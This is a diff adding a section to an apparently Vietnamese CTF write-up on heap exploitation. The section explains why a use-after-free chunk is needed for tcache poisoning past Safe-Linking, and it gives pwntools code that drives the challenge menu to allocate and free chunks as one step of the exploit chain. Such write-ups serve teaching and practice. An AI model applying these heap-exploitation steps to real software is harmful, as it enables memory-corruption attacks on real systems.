@@ -174,3 +174,20 @@ log.info('libc.address: '+hex(libc.address))
 
 Safe-Linking → Fake chunk → Thay đổi con trỏ description → environ → Libc Stack.
 
+Để ghi đè được con trỏ trong danh sách tcache bins thì cần có 1 chunk có bug Use-After-Free.
+Vì thế ta `malloc()` để lấy chunk trong small bins ra rồi `free()` để dẩy vào tcache bins. Và `free()` thêm 1 chunk nữa để ghi đè fake chunk.
+
+```py
+p.sendlineafter(b'choice:',b'1')
+p.sendlineafter(b'Index:',str(9).encode())
+p.sendafter(b'name:',b'B'*8)
+p.sendlineafter(b'price:',str(0x10101010).encode())
+p.sendlineafter(b'score:',str(0x10101010).encode())
+p.sendafter(b'description:',b'A'*0x100)
+p.sendafter(b'manufacturer:',b'B'*0x18)
+
+p.sendlineafter(b'choice:',b'3')
+p.sendlineafter(b'Index:',str(0).encode())
+p.sendlineafter(b'choice:',b'3')
+p.sendlineafter(b'Index:',str(9).encode())
+```
